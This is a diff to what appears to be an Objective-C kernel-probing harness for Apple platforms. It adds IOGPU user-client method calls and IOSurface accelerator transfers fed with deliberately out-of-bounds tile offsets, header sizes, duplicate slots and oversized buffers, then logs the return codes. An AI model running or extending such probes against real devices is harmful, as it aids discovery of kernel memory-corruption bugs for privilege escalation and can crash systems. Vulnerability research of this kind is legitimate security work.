@@ -3257,6 +3257,14 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 memcpy(&wqCqId, wqCqOut, 4);
                             }
                             if (wqCqIn) free(wqCqIn);
+                            uint64_t wqNqOut[2] = {0}; size_t wqNqOutSz = sizeof(wqNqOut);
+                            uint64_t wqNqArgs[2] = { 0x1000ULL, 1ULL };
+                            kern_return_t wqNqKr = io->callMethod(wqConn, 14, wqNqArgs, 2, NULL, 0, NULL, NULL, wqNqOut, &wqNqOutSz);
+                            uint32_t wqNqId = (wqNqKr == KERN_SUCCESS) ? (uint32_t)(wqNqOut[1] & 0xffffffffULL) : 0;
+                            if (wqCqId && wqNqKr == KERN_SUCCESS && wqNqId) {
+                                uint64_t wqSnq[2] = { (uint64_t)wqCqId, (uint64_t)wqNqId };
+                                io->callMethod(wqConn, 24, wqSnq, 2, NULL, 0, NULL, NULL, NULL, NULL);
+                            }
                             uint64_t wqSArgs[2] = { 0x4000, 0 }; uint64_t wqCmd[2] = {0}, wqSeg[2] = {0}; size_t wqCmdSz = sizeof(wqCmd), wqSegSz = sizeof(wqSeg);
                             kern_return_t wC1 = io->callMethod(wqConn, 12, wqSArgs, 2, NULL, 0, NULL, NULL, wqCmd, &wqCmdSz);
                             kern_return_t wC2 = io->callMethod(wqConn, 12, wqSArgs, 2, NULL, 0, NULL, NULL, wqSeg, &wqSegSz);
@@ -3264,11 +3272,12 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                             if (wqCqId && wC1 == KERN_SUCCESS && wC2 == KERN_SUCCESS && wqCmd[0] && wqSeg[0] && wqCbIn) {
                                 uint32_t *wSegP = (uint32_t *)(uintptr_t)wqSeg[0];
                                 memset(wSegP, 0, 0x200);
-                                wSegP[0] = 1; wSegP[2] = 1U; wSegP[3] = 0xC0000001U; wSegP[4] = 0U; wSegP[5] = 0x28U;
+                                uint32_t wCid = 2U, wCs = 0x10U;
+                                wSegP[0] = 1; wSegP[2] = 1U; wSegP[3] = 0xC0000001U; wSegP[4] = 0U; wSegP[5] = wCs;
                                 uint8_t *wBase = (uint8_t *)(uintptr_t)wqCmd[0];
                                 memset(wBase, 0, 0x100);
-                                uint32_t wCid = 2U, wCs = 0x28U;
-                                memcpy(wBase + 0, &wCid, 4); memcpy(wBase + 4, &wCs, 4);
+                                uint64_t wSleepMs = 5ULL;
+                                memcpy(wBase + 0, &wCid, 4); memcpy(wBase + 4, &wCs, 4); memcpy(wBase + 8, &wSleepMs, 8);
                                 uint32_t wCmdId = (uint32_t)(wqCmd[1] >> 32), wSegId = (uint32_t)(wqSeg[1] >> 32);
                                 memset(wqCbIn, 0, subHitSz);
                                 memcpy(wqCbIn + 0, &wCmdId, 4); memcpy(wqCbIn + 4, &wSegId, 4); memcpy(wqCbIn + 16, &wCs, 4);
@@ -3288,11 +3297,15 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 io->callMethod(wqConn, 7, &dwCq, 1, NULL, 0, NULL, NULL, NULL, NULL);
                             }
                             io->serviceClose(wqConn);
-                            uint32_t wo1 = 0, wo2 = 0;
+                            uint32_t wo1 = 0, wo2 = 0, wo3 = 0;
                             KPQueryRegionTopObjID((vm_address_t)wqCmd[0], &wo1, NULL);
                             KPQueryRegionTopObjID((vm_address_t)wqSeg[0], &wo2, NULL);
                             KPDeallocateIfSameObj((vm_address_t)wqCmd[0], 0x4000, wo1);
                             KPDeallocateIfSameObj((vm_address_t)wqSeg[0], 0x4000, wo2);
+                            if (wqNqKr == KERN_SUCCESS && wqNqOut[0]) {
+                                KPQueryRegionTopObjID((vm_address_t)wqNqOut[0], &wo3, NULL);
+                                KPDeallocateIfSameObj((vm_address_t)wqNqOut[0], 0x8000, wo3);
+                            }
                         }
                         [report appendFormat:@"  IOGPU wq_burst(162.13): ok=%d nomem=%d nores=%d oth=%d(0x%x)\n",
                          wqSubOk, wqNoMem, wqNoRes, wqOthErr, wqFirstErr];
@@ -5049,7 +5062,24 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                         @{ @"label": @"dEmpty", @"val": @{} },
                         @{ @"label": @"aEmpty", @"val": @[] }
                     ];
-                    for (NSDictionary *ec in extraComm) {
+                    // CommApi structured slot/type header candidates inside NSArray<NSData *> (27.3b1 Comm API slot/outbound checks)
+                    NSMutableArray<NSDictionary *> *commArray = [NSMutableArray arrayWithArray:extraComm];
+                    for (uint32_t ct = 0; ct <= 8; ct++) {
+                        uint32_t hdr16[4] = { ct, 0, 16, 0 };
+                        uint32_t hdr64[16] = { ct, 64, 0, 0 };
+                        [commArray addObject:@{ @"label": [NSString stringWithFormat:@"t%u_16", ct], @"val": @[ [NSData dataWithBytes:hdr16 length:sizeof(hdr16)] ] }];
+                        [commArray addObject:@{ @"label": [NSString stringWithFormat:@"t%u_64", ct], @"val": @[ [NSData dataWithBytes:hdr64 length:sizeof(hdr64)] ] }];
+                    }
+                    {
+                        uint32_t pairA[16] = { 1, 64, 0, 0 };
+                        uint32_t pairB[16] = { 1, 64, 0, 0 };
+                        [commArray addObject:@{ @"label": @"dupSlot", @"val": @[ [NSData dataWithBytes:pairA length:sizeof(pairA)], [NSData dataWithBytes:pairB length:sizeof(pairB)] ] }];
+                        uint8_t huge[4096] = {0};
+                        uint32_t hHdr[4] = { 0, 4096, 0x10000000U, 0 };
+                        memcpy(huge, hHdr, sizeof(hHdr));
+                        [commArray addObject:@{ @"label": @"oobOut4k", @"val": @[ [NSData dataWithBytes:huge length:sizeof(huge)] ] }];
+                    }
+                    for (NSDictionary *ec in commArray) {
                         @try {
                             kern_return_t ckr4 = fTransfer(accel, liveSurf, dstComm,
                                                            (__bridge CFDictionaryRef)@{ extraKeyMap[@"Comm"]: ec[@"val"] },
@@ -5326,6 +5356,8 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                         ]
                     };
                     IOSurfaceRef htpcOobSurf = IOSurfaceCreate((__bridge CFDictionaryRef)htpcOobProps);
+                    size_t htpcOobAllocSz = htpcOobSurf ? IOSurfaceGetAllocSize(htpcOobSurf) : 0;
+                    size_t htpcOobPlanes = htpcOobSurf ? IOSurfaceGetPlaneCount(htpcOobSurf) : 0;
                     if (htpcOobSurf && tileDst && fTransfer) {
                         @try { htpcOobKr = fTransfer(accel, htpcOobSurf, tileDst, NULL, NULL, NULL, NULL); }
                         @catch (NSException *ex) { (void)ex; htpcOobKr = (kern_return_t)0xe00002bc; }
@@ -5333,6 +5365,46 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                         htpcOobKr = (kern_return_t)0xe00002bd;
                     }
                     if (htpcOobSurf) CFRelease(htpcOobSurf);
+
+                    // '&w10' tiled/compressed IOSurface with explicit out-of-bounds CompressedTileDataOffset/HeaderSize -> fTransfer & fTransform
+                    kern_return_t w10TileOobKr = (kern_return_t)0xe00002c7, w10TrKr = (kern_return_t)0xe00002c7;
+                    size_t w10TileSz = 0, w10TilePl = 0;
+                    NSDictionary *w10TileOobProps = @{
+                        (__bridge NSString *)kIOSurfaceWidth: @64,
+                        (__bridge NSString *)kIOSurfaceHeight: @64,
+                        (__bridge NSString *)kIOSurfacePixelFormat: @((uint32_t)'&w10'),
+                        (__bridge NSString *)kIOSurfaceAllocSize: @16384,
+                        @"IOSurfacePlaneInfo": @[
+                            @{
+                                @"IOSurfacePlaneWidth": @64, @"IOSurfacePlaneHeight": @64,
+                                @"IOSurfacePlaneBytesPerRow": @64, @"IOSurfacePlaneOffset": @0, @"IOSurfacePlaneSize": @4096,
+                                @"IOSurfacePlaneBytesPerCompressedTileHeader": @4,
+                                @"IOSurfacePlaneCompressedTileDataOffset": @32768,
+                                @"IOSurfacePlaneCompressedTileDataSize": @8192,
+                                @"IOSurfacePlaneCompressedTileHeaderSize": @16384,
+                                @"IOSurfacePlaneWidthInCompressedTiles": @4,
+                                @"IOSurfacePlaneHeightInCompressedTiles": @4
+                            },
+                            @{
+                                @"IOSurfacePlaneWidth": @32, @"IOSurfacePlaneHeight": @32,
+                                @"IOSurfacePlaneBytesPerRow": @64, @"IOSurfacePlaneOffset": @4096, @"IOSurfacePlaneSize": @2048
+                            }
+                        ]
+                    };
+                    IOSurfaceRef w10TileSurf = IOSurfaceCreate((__bridge CFDictionaryRef)w10TileOobProps);
+                    if (w10TileSurf) {
+                        w10TileSz = IOSurfaceGetAllocSize(w10TileSurf);
+                        w10TilePl = IOSurfaceGetPlaneCount(w10TileSurf);
+                        if (tileDst && fTransfer) {
+                            @try { w10TileOobKr = fTransfer(accel, w10TileSurf, tileDst, NULL, NULL, NULL, NULL); }
+                            @catch (NSException *ex) { (void)ex; w10TileOobKr = (kern_return_t)0xe00002bc; }
+                        }
+                        if (tileDst && fTransform) {
+                            @try { w10TrKr = fTransform(accel, w10TileSurf, tileDst, NULL, NULL, NULL, NULL, NULL); }
+                            @catch (NSException *ex) { (void)ex; w10TrKr = (kern_return_t)0xe00002bc; }
+                        }
+                        CFRelease(w10TileSurf);
+                    }
 
                     NSDictionary *htpcMetaProps = @{
                         (__bridge NSString *)kIOSurfaceWidth: @64,
@@ -5452,8 +5524,9 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                         } @catch (NSException *ex) { (void)ex; asyncFlushKr = (kern_return_t)0xe00002bc; }
                     }
                     if (tileDst) CFRelease(tileDst);
-                    [report appendFormat:@"  IOSA 27.3 tile/filter: w10=0x%x htpcOob=0x%x htpcMeta=0x%x yNeg=0x%x yBig=0x%x rectNeg=0x%x trZero=0x%x trComm=0x%x fltScale=0x%x h64=(hi=0x%x,neg=0x%x,afl=0x%x) moreKeys=[%@] allCstrs=[%@]\n",
-                     (unsigned)w10Kr, (unsigned)htpcOobKr, (unsigned)htpcMetaKr,
+                    [report appendFormat:@"  IOSA 27.3 tile/filter: w10=0x%x w10Oob=(sz=%zu,pl=%zu,xf=0x%x,tr=0x%x) htpcOob=(sz=%zu,pl=%zu,kr=0x%x) htpcMeta=0x%x yNeg=0x%x yBig=0x%x rectNeg=0x%x trZero=0x%x trComm=0x%x fltScale=0x%x h64=(hi=0x%x,neg=0x%x,afl=0x%x) moreKeys=[%@] allCstrs=[%@]\n",
+                     (unsigned)w10Kr, w10TileSz, w10TilePl, (unsigned)w10TileOobKr, (unsigned)w10TrKr,
+                     htpcOobAllocSz, htpcOobPlanes, (unsigned)htpcOobKr, (unsigned)htpcMetaKr,
                      (unsigned)yNegKr, (unsigned)yBigKr, (unsigned)rectNegKr, (unsigned)trZeroKr, (unsigned)trCommKr, (unsigned)fltScaleKr,
                      (unsigned)h64HiKr, (unsigned)h64NegKr, (unsigned)asyncFlushKr,
                      moreKeyHits.count ? [moreKeyHits componentsJoinedByString:@","] : @"none",
